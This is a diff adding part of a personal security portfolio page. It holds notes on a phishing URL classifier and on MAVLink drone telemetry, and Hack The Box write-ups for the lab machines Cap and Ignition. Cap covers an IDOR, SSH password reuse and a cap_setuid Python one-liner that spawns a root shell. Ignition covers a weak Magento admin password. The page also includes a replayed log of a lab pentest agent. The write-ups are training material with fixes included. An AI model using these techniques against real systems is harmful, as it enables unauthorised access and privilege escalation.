+## What the model sees
+
+It is a Random Forest over 20 features taken from the text of the URL: length, dots and hyphens, share of digits, Shannon entropy, an IP in place of a domain, link shorteners, and words such as *login* or *verify*. It never visits the page.
+
+## Where the bias comes from
+
+The public dataset has around 550,000 labelled URLs. Its legitimate examples are mostly content pages with long paths. Bare domains such as `google.com` hardly appear.
+
+So the model learned that a legitimate URL has a path. A short, famous domain without one looks unusual to it.
+
+> The test set comes from the same source as the training set, so it shares the gap. A good score could not reveal it.
+
+## What I would change
+
+- Add popular root domains to the training data, or check an allowlist such as Tranco first.
+- Add domain age as a feature, because the text alone cannot show reputation.
+- Keep a small hand-written test set of URLs people really type, and report it next to the main score.
+
+The limitation is documented in the [project README](https://github.com/marfern3/phishing-url-classifier).
+</script>
+<script type="text/markdown" class="note" id="md-mavlink" data-title="Listening to a drone over MAVLink" data-date="2026-12-09" data-cat="Drones" data-sum="Reading live telemetry from a simulated ArduPilot copter in Python, and why the protocol interests a security person.">
+I am learning drone programming in simulation before buying hardware. ArduPilot SITL runs the real flight firmware on my Mac, and my Python script talks to it over the network.
+
+## The pieces
+
+- **Flight controller:** keeps the aircraft stable, hundreds of times per second.
+- **ArduPilot:** the firmware on that board. SITL is the same code compiled for a computer.
+- **MAVLink:** the message protocol that everything uses to talk to the drone.
+- **Ground station:** MAVProxy, or my own script.
+
+## Getting a copy of the telemetry
+
+In the simulator's MAVProxy console, this sends a second copy of every message to a port of my choice:
+
+```text
+output add 127.0.0.1:14551
+```
+
+## Reading altitude and heading
+
+```python
+from pymavlink import mavutil
+
+link = mavutil.mavlink_connection("udpin:127.0.0.1:14551")
+link.wait_heartbeat()  # blocks until a drone says it is alive
+
+while True:
+    msg = link.recv_match(type="GLOBAL_POSITION_INT", blocking=True)
+    altitude = msg.relative_alt / 1000  # millimetres to metres
+    heading = msg.hdg / 100             # centidegrees to degrees
+    print(f"{altitude:.2f} m  {heading:.2f} deg")
+```
+
+MAVLink sends small integer units to avoid decimals over a slow radio link. Forget the division and your drone is flying at 10,000 metres.
+
+## Why this is a security topic
+
+MAVLink 1 has no authentication: whoever can reach the link can speak on it. MAVLink 2 adds message signing, but it is optional.
+
+A script that listens to a stream and notices when something looks wrong is also the skeleton of an intrusion detection system. That is where I want to take this project.
+
+## Next
+
+Battery and flight mode, shown on a panel that refreshes in place.
+</script>
+
+<script type="text/markdown" class="note" id="md-cap" data-title="Cap: an ID in a URL and a Python capability" data-date="2026-09-02" data-cat="HTB machines" data-sum="Hack The Box, Linux, easy. An IDOR hands over another user’s packet capture; a reused FTP password gets a shell; a capability on Python gives root.">
+Cap is a retired Linux machine on Hack The Box. The web app trusts an ID in the URL, and once inside, a single Linux capability is the whole path to root.
+
+## Recon
+
+```bash
+nmap -sC -sV $TARGET
+```
+
+Three services: FTP (21), SSH (22) and an HTTP dashboard on 80 (Gunicorn). The dashboard offers a "Security Snapshot" that captures live traffic.
+
+## The IDOR
+
+Each snapshot is saved at `/data/<id>`, and the id in the URL is my own session's. Changing it to `/data/0` downloads a capture that is not mine.
+
+Opening `0.pcap` in Wireshark, the FTP login for user **nathan** is there in plain text — FTP sends credentials unencrypted.
+
+> An ID in a URL is an invitation to change it. The server never checked that the capture belonged to me.
+
+## Foothold
+
+The same password works over SSH. Credential reuse across services is the real finding, not the protocol.
+
+```bash
+ssh nathan@$TARGET      # user flag
+```
+
+## Privilege escalation
+
+```bash
+getcap -r / 2>/dev/null
+# /usr/bin/python3.8 = cap_setuid+ep
+```
+
+`cap_setuid` lets a process change its UID with no SUID bit in sight. Python can call it directly:
+
+```bash
+/usr/bin/python3.8 -c 'import os; os.setuid(0); os.system("/bin/bash")'   # root
+```
+
+## How to fix it
+
+- Tie each capture to its owner and check that ownership on every request.
+- Do not reuse the FTP password for SSH, and prefer SFTP so it is never sent in clear.
+- Drop `cap_setuid` from the Python binary; almost nothing needs it.
+
+## What I kept
+
+- Try changing any numeric ID you are handed.
+- `getcap -r /` belongs next to `sudo -l` in my first look at a Linux box.
+</script>
+<script type="text/markdown" class="note" id="md-ignition" data-title="Ignition: one weak password" data-date="2026-08-28" data-cat="HTB machines" data-sum="Hack The Box Starting Point, Linux, very easy. No exploit chain — a Magento admin panel with a guessable password, and a redirect worth noticing.">
+Ignition is a very easy Linux box from the Hack The Box Starting Point. There is no exploit chain — the whole box is one weak password, and getting to it is the lesson.
+
+## Recon
+
+```bash
+nmap -sC -sV $TARGET
+```
+
+Only port 80. Visiting the IP redirects to `http://ignition.htb`, a hostname my machine cannot resolve, so I map it by hand:
+
+```bash
+echo "$TARGET ignition.htb" | sudo tee -a /etc/hosts
+```
+
+The site is a **Magento** store.
+
+> Resolve a redirect's hostname before deciding a box is empty. The IP on its own showed almost nothing.
+
+## The weak password
+
+Magento's admin panel sits at `/admin`. It locks an account after a few wrong attempts, so brute forcing is the wrong move — it would only lock me out. Instead I try a short list of weak passwords by hand. `admin` / `qwerty123` works, and the flag is on the dashboard.
+
+## How to fix it
+
+- Enforce a real password policy on admin accounts.
+- Keep the admin panel behind an allowlist or a VPN, not on the open internet.
+
+## What I kept
+
+- Account lockout defeats brute force, not a person trying five obvious passwords.
+- A redirect to a `.htb` name means "add me to /etc/hosts" before anything else.
+</script>
+
+<script src="https://cdn.jsdelivr.net/npm/marked@15.0.12/marked.min.js"></script>
+<script>
+{
+const $=i=>document.getElementById(i),esc=s=>s.replace(/[&<>"']/g,c=>'&#'+c.charCodeAt(0)+';');
+const G='https://github.com/marfern3/';
+
+/* AGENT RUN */
+const runs=[
+ {c:'recon_target',r:'Finds one web service, OWASP Juice Shop.',p:'3000 open',k:'',l:"[TOOL] recon_target({'target':'127.0.0.1','ports':'3000'})\n       port 3000 open · HTTP fingerprint confirms \"OWASP Juice Shop\""},
+ {c:'fuzz_target',r:'Finds open routes and 18 endpoints that return error 500.',p:'3000 open',k:'',l:"[TOOL] fuzz_target({'target':'http://127.0.0.1:3000'})\n       routes /robots.txt /assets /ftp ... + 18 endpoints with error 500 under /api"},
+ {c:'inspect_endpoint',r:'Looks closer at /api. Connection refused.',p:'refused',k:'b',l:"[TOOL] inspect_endpoint({'url':'http://127.0.0.1:3000/api'})\n       error: Connection refused"},
+ {c:'recon_target',r:'Checks the port again before concluding.',p:'no answer',k:'d',l:"[TOOL] recon_target({'target':'127.0.0.1','ports':'3000'})\n       open_ports: []  (the port is no longer responding)"},
+ {c:'final_report',r:'Names its own request as the likely cause.',p:'possible DoS',k:'d',l:"[AGENT]\nAttempted inspection of /api: \"Connection refused\". A fresh recon_target\nconfirmed port 3000 is no longer open. The last action before the failure\nwas inspect_endpoint on /api — likely an accidental Denial of Service (DoS)."}];
+$('turns').innerHTML=runs.map((t,i)=>`<button type="button" class="turn" aria-pressed="false" data-i="${i}"><span class="t"><span class="n">turn ${i+1}</span><b>${t.c}</b><span class="r">${t.r}</span></span><span class="port ${t.k}">${t.p}</span></button>`).join('');
+const pick=i=>{document.querySelectorAll('.turn').forEach((b,j)=>b.setAttribute('aria-pressed',j===i));$('log').innerHTML=runs[i].l.replace(/\[(TOOL|AGENT)\]/g,'<span class="c">[$1]</span>');$('logbox').hidden=false};
+let tm;$('turns').onclick=e=>{const b=e.target.closest('.turn');if(b){clearInterval(tm);pick(+b.dataset.i)}};
+$('replay').onclick=()=>{clearInterval(tm);let i=0;pick(0);tm=setInterval(()=>{i++;pick(i);if(i>=runs.length-1)clearInterval(tm)},1500)};
+
+/* PROJECTS */
+const projects=[
+ {n:'4',u:'tools it chooses between',t:'Pentest agent',d:'A local language model starts with recon, then decides when to fuzz, look up CVEs or inspect an endpoint. A fixed allowlist keeps it inside the lab.',w:'documented on one lab so far',s:'Python · Qwen3-14B · nmap · ffuf',a:[['Code',G+'Pentest-agent']]},
+ {n:'19',u:'ports checked per host',t:'Attack surface mapper',d:'Finds a domain’s live subdomains, scans common ports, reads the technology from HTTP headers and flags risky exposure in an HTML report.',w:'wildcard DNS inflates the subdomain list',s:'Python · crt.sh · sockets · unit tests',a:[['Code',G+'attack-surface-mapper']]},
+ {n:'0.95',u:'ROC-AUC on test set',t:'Phishing URL classifier',d:'Scores a URL from its text alone, without opening the page, and shows which features weighed most.',w:'distrusts some famous home pages — the dataset explains why',s:'Python · scikit-learn · Random Forest',a:[['Code',G+'phishing-url-classifier'],['Why','#note-phishing-bias']]},
+ {n:'0',u:'files sent to the cloud',t:'Linux config analyzer',d:'Reads files such as sshd_config and reports misconfigurations with severity and fix, using a model on the same machine.',w:'results vary between runs; misses two-setting problems',s:'Python · Ollama · Llama 3',a:[['Code',G+'vuln-config-analyzer']]},
+ {n:'81.8%',u:'validation accuracy',t:'Recyclable waste classifier',d:'Recognises six kinds of waste in a photo and suggests the right container.',w:'confuses clear glass with plastic',s:'Python · TensorFlow · MobileNetV2',a:[['Code',G+'trash-classifier']]},
+ {n:'sim',u:'in progress',t:'Drone telemetry',d:'Reads live altitude and heading from a simulated ArduPilot copter. The goal is a monitor that notices when the traffic looks wrong.',w:'listens but does not command the drone yet',s:'Python · pymavlink · ArduPilot SITL',a:[['Read the note','#note-mavlink']]},
+ {n:'live',u:'runs in your browser',t:'Drop Defender',d:'Simulates a limited product drop and sorts each order into person or resale bot.',w:'orders are simulated and the rules simplified',s:'JavaScript · no dependencies',a:[['Demo','https://marfern3.github.io/drop-defender/'],['Code',G+'drop-defender']]}
+];
+const link=([t,h])=>`<a href="${h}">${t}</a>`;
+$('plist').innerHTML=projects.map(p=>`<div class="proj"><div><div class="num">${p.n}</div><small>${p.u}</small></div><div><h3>${p.t}</h3><p>${p.d}</p><p class="lim"><b>limit</b> — ${p.w}</p><p class="stk">${p.s}</p></div><div class="links">${p.a.map(link).join('')}</div></div>`).join('');
+
+/* NOTES */
+const notes=[...document.querySelectorAll('.note')].map(s=>({id:s.id.slice(3),t:s.dataset.title,d:s.dataset.date,c:s.dataset.cat,s:s.dataset.sum,md:s.textContent.trim()})).sort((a,b)=>b.d.localeCompare(a.d));
+const day=d=>{const[y,m,n]=d.split('-').map(Number);return new Date(y,m-1,n).toLocaleDateString('en-GB',{day:'numeric',month:'short',year:'numeric'})};
+const nbNotes=notes.filter(n=>n.c!=='HTB machines');
+const cats=[...new Set(nbNotes.map(n=>n.c))];
+$('ncat').innerHTML=cats.map(c=>`<h4>${esc(c)}/</h4>`+nbNotes.filter(n=>n.c===c).map(n=>`<a href="#note-${n.id}">${esc(n.t.length>30?n.t.slice(0,28)+'…':n.t)}</a>`).join('')).join('');
+$('nlist').innerHTML=nbNotes.map(n=>`<a class="nrow" href="#note-${n.id}"><span class="nm"><h3>${esc(n.t)}</h3><span class="k">${esc(n.c)}</span><time>${day(n.d)}</time></span><p>${esc(n.s)}</p></a>`).join('');
+const machines=[
+ {t:'Nibbles',os:'Linux',diff:'Easy',dc:'e',k:'Arbitrary file upload in Nibbleblog, then a sudo script anyone could rewrite.',id:'nibbles'},
+ {t:'Cap',os:'Linux',diff:'Easy',dc:'e',k:'An ID in a URL hands over another user’s packet capture; a Python capability gives root.',id:'cap'},
+ {t:'Ignition',os:'Linux',diff:'Very Easy',dc:'e',k:'A Magento store opened by a single weak admin password.',id:'ignition'}
+];
+$('mlist').innerHTML=machines.map(m=>`<a class="mcard" href="#note-${m.id}"><span class="mh"><span class="pill ${m.dc}">${esc(m.diff)}</span><span>${esc(m.os)}</span></span><h3>${esc(m.t)}</h3><p>${esc(m.k)}</p><span class="go">read writeup →</span></a>`).join('');
+
+const copy=async(b,t)=>{const o=b.textContent;try{await navigator.clipboard.writeText(t);b.textContent='✓ copied'}catch{b.textContent='select &amp; copy'}setTimeout(()=>b.textContent=o,1500)};
+const show=n=>{
+ const a=$('art');a.innerHTML=`<span class="tag">// ${esc(n.c)}</span><h1 style="margin-top:10px">${esc(n.t)}</h1><p class="meta">${day(n.d)} · ${Math.max(1,Math.round(n.md.split(/\s+/).length/200))} min read</p>`+(window.marked?marked.parse(n.md):`<pre>${esc(n.md)}</pre>`);
+ a.querySelectorAll('pre').forEach(p=>{const w=document.createElement('div'),b=document.createElement('button'),t=p.textContent;w.className='cp';b.type='button';b.textContent='copy';b.onclick=()=>copy(b,t);p.replaceWith(w);w.append(p,b)});
+ a.querySelectorAll('table').forEach(t=>{const w=document.createElement('div');w.className='scroll';t.replaceWith(w);w.append(t)});
+ $('nnav').innerHTML='<b>// notes</b>'+notes.map(x=>`<a href="#note-${x.id}"${x===n?' aria-current="page"':''}>${esc(x.t)}</a>`).join('');
+ const tocEl=$('toc');tocEl.innerHTML='<b>// on this page</b>';a.querySelectorAll('h2').forEach(h=>{const b=document.createElement('button');b.type='button';b.textContent=h.textContent;b.onclick=()=>h.scrollIntoView();tocEl.append(b)});
+};
+const route=()=>{const h=location.hash.slice(1),n=h.startsWith('note-')&&notes.find(x=>'note-'+x.id===h);
+ $('homeview').hidden=!!n;$('noteview').hidden=!n;
+ if(n){show(n);scrollTo(0,0);$('art').focus()}else{const el=h&&$(h);if(!h||h==='home')scrollTo(0,0);else if(el)el.scrollIntoView()}};
+addEventListener('hashchange',route);route();
+document.addEventListener('click',e=>{const a=e.target.closest('a[href^="#"]');if(a&&a.getAttribute('href')===location.hash)route()});
+
+/* SEARCH */
+const idx=[...projects.map(p=>({t:p.t,k:'project',h:'#projects',s:p.d,x:[p.t,p.d,p.s,p.w].join(' ')})),...notes.map(n=>({t:n.t,k:n.c,h:'#note-'+n.id,s:n.s,x:n.t+' '+n.s+' '+n.md}))];
+const find=()=>{const w=$('q').value.toLowerCase().split(/\s+/).filter(Boolean),r=idx.filter(i=>w.every(v=>i.x.toLowerCase().includes(v)));$('res').innerHTML=r.length?r.map(i=>`<a href="${i.h}"><b>${esc(i.t)}</b><span>${esc(i.k)} · ${esc(i.s)}</span></a>`).join(''):'<a style="cursor:default"><span>no matches — try nmap, smb, phishing, sudo</span></a>'};
+const open=()=>{if(!$('dlg').open){$('q').value='';find();$('dlg').showModal();$('q').focus()}};
+$('find').onclick=open;$('dx').onclick=()=>$('dlg').close();$('q').oninput=find;$('q').onkeydown=e=>{if(e.key==='Enter')$('res').querySelector('a[href]')?.click()};
+$('res').onclick=e=>{if(e.target.closest('a[href]'))$('dlg').close()};$('dlg').onclick=e=>{if(e.target===$('dlg'))$('dlg').close()};
+addEventListener('keydown',e=>{if((e.ctrlKey||e.metaKey)&&e.key.toLowerCase()==='k'){e.preventDefault();open()}});
+}
+</script>
+</body></html>
